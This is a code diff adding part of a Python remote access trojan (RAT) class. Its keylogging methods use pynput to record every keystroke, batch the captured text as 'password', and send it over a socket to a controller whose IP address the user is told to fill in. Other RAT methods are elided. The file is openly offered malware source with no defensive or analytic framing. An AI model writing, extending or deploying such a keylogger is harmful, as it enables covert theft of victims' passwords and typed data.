@@ -1,0 +1,39 @@
+import socket
+import subprocess
+import pyautogui
+import pynput.keyboard
+import time
+import os
+import re
+from pynput.keyboard import GlobalHotKeys
+
+class RAT:
+    # ... (Keep the existing code for RAT initialization and basic functionality)
+
+    def start_keylogging(self):
+        self.keyboard_listener = pynput.keyboard.Listener(on_press=self.on_press)
+        self.keyboard_listener.start()
+        print("[*] Listening for keyboard input...")
+
+    def stop_keylogging(self):
+        self.keyboard_listener.stop()
+        print("[*] Keylogging stopped.")
+
+    def on_press(self, key):
+        try:
+            self.keyboard_buffer.append(str(key.char))
+            if len(self.keyboard_buffer) >= 200:
+                password = "".join(self.keyboard_buffer)
+                self.connection.send(password.encode())
+                self.keyboard_buffer.clear()
+        except AttributeError:
+            pass
+
+    # ... (Keep the existing code for other RAT methods)
+
+if __name__ == "__main__":
+    ip = "127.0.0.1"  # Replace with your IP address
+    port = 12345
+    rat = RAT(ip, port)
+    rat.run()
+
